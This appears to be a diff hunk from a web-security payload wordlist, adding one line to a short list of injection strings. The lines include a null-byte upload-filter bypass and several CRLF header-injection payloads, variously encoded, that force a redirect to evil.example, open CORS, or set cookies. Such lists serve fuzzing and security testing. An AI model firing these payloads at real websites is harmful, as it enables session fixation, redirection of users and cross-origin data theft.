@@ -9,3 +9,4 @@ file.php%00.jpg
 %0D%0ARefresh:0;url=http://evil.example
 %0d%0aAccess-Control-Allow-Origin:%20*
 %250d%250aSet-Cookie:%2520a=b
+%e5%98%8dSet-cookie%3acrlf%3dinjection
